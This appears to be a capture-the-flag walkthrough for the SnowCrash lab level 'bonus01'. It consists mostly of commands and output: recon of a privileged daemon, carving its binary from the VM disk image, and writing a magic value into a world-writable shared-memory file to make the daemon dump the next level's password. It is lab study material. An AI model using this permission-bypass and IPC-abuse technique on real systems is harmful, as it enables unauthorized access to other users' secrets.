@@ -1,0 +1,106 @@
+bonus01 — session transcript (real terminal output from the SnowCrash VM)
+=========================================================================
+
+$ ssh -p 4242 bonus01@127.0.0.1
+bonus01@snowcrash:~$ cat README
+The New Government broadcasts on all frequencies. Are you listening?
+
+bonus01@snowcrash:~$ id
+uid=3001(bonus01) gid=3001(bonus01) groups=3001(bonus01),1001(levelgroup)
+
+bonus01@snowcrash:~$ ls -la ~
+-r--r--r-- 1 bonus01 bonus01   69 Jun  9  2026 README
+(only dotfiles besides README)
+
+----------------------------------------------------------------------
+Recon: find what runs as flagbonus01 and what we share with it
+----------------------------------------------------------------------
+
+bonus01@snowcrash:~$ ps aux | grep -i ng | grep -v grep
+flagbon+  775  0.0  0.0  2688  932 ?  S  09:40  0:00 /opt/snowcrash/bonus01/ng
+
+bonus01@snowcrash:~$ ls -la /opt/snowcrash/bonus01/
+-rwxr-x--- 1 flagbonus01 flagbonus01 16936 Jun  9  2026 ng      # cannot read/exec
+
+bonus01@snowcrash:~$ ls -la /dev/shm/
+-rw-rw-rw- 1 flagbonus01 flagbonus01 64 ...  ng_channel         # world rw
+
+bonus01@snowcrash:~$ systemctl cat ng.service
+[Unit]
+Description=Snow Crash bonus01 — NG shared-memory channel daemon
+[Service]
+Type=forking
+User=flagbonus01
+Group=flagbonus01
+ExecStart=/opt/snowcrash/bonus01/ng
+Restart=always
+RestartSec=5
+# shm_open is O_CREAT|O_TRUNC mode 0666; umask cleared so it stays world-writable
+UMask=0000
+KillMode=control-group
+
+----------------------------------------------------------------------
+Dead ends (confirmed empirically)
+----------------------------------------------------------------------
+
+# daemon state: sleeping, no CPU, no sockets, not polling the channel
+bonus01@snowcrash:~$ grep State /proc/775/status
+State:	S (sleeping)
+bonus01@snowcrash:~$ cat /proc/775/net/udp /proc/775/net/raw /proc/775/net/packet
+# nothing owned by uid 4001 (flagbonus01)
+
+# write a marker, wait a full minute -> untouched -> daemon does NOT read raw writes
+#   (and FUTEX_WAKE at every 4-byte offset returns "0 woken" -> no futex waiter;
+#    a 130s / 4.8e9-read mmap spin caught no broadcast -> nothing is periodic)
+
+----------------------------------------------------------------------
+Read the binary from the host VDI (read-only, no root)
+----------------------------------------------------------------------
+
+host$ VDI="VirtualBox VMs/SnowCrash/SnowCrash-disk001.vdi"
+host$ LC_ALL=C grep -a -b -o -m10 'ng_channel' "$VDI"
+752480168:ng_channel
+878071816:ng_channel
+...
+host$ dd if="$VDI" bs=1 skip=878063616 count=70000 of=two.bin
+host$ # carve ELF at \x7fELF headers -> elfA.bin
+host$ file elfA.bin
+elfA.bin: ELF 64-bit LSB pie executable, x86-64, dynamically linked, not stripped
+
+host$ strings -n4 elfA.bin
+/ng_channel
+/home/flagbonus01/.flag
+relay channel initialised at /ng_channel (%zu bytes)
+polling loop started (interval: %ds)
+relay response written
+ng.c
+
+host$ objdump -d -M intel elfA.bin   # main, trigger:
+    14e5:  call   sleep               ; sleep(2)
+    14ea:  mov    eax,DWORD PTR [rbx]  ; channel[0..3]
+    14ec:  xor    ah,ah               ; mask byte 1
+    14ee:  cmp    eax,0x13370042      ; == magic "1337 0042"
+    ...                               ; on match: read .flag -> channel+0xc
+
+----------------------------------------------------------------------
+Exploit: tune to 0x13370042, read the flag at channel offset 12
+----------------------------------------------------------------------
+
+bonus01@snowcrash:~$ printf '\x42\x00\x37\x13' > /dev/shm/ng_channel
+bonus01@snowcrash:~$ sleep 3
+bonus01@snowcrash:~$ dd if=/dev/shm/ng_channel bs=1 skip=12 2>/dev/null | tr -d '\0'; echo
+fa6v5ateaw21peobuub8ipe6s
+
+# raw channel after the broadcast (bytes 0..11 cleared by the daemon, flag at 12):
+#   00 00 00 00 00 00 00 00 00 00 00 00 66 61 36 76 35 61 74 65 61 77 32 31 ...
+#                                       f  a  6  v  5  a  t  e  a  w  2  1  ...
+
+----------------------------------------------------------------------
+Verify: the flag is the bonus02 password
+----------------------------------------------------------------------
+
+$ ssh -p 4242 bonus02@127.0.0.1          # password: fa6v5ateaw21peobuub8ipe6s
+bonus02@snowcrash:~$ id
+uid=3002(bonus02) gid=3002(bonus02) groups=3002(bonus02),1001(levelgroup),4009(bonus02_grp)
+
+bonus01 SOLVED. Flag (bonus02 password): fa6v5ateaw21peobuub8ipe6s
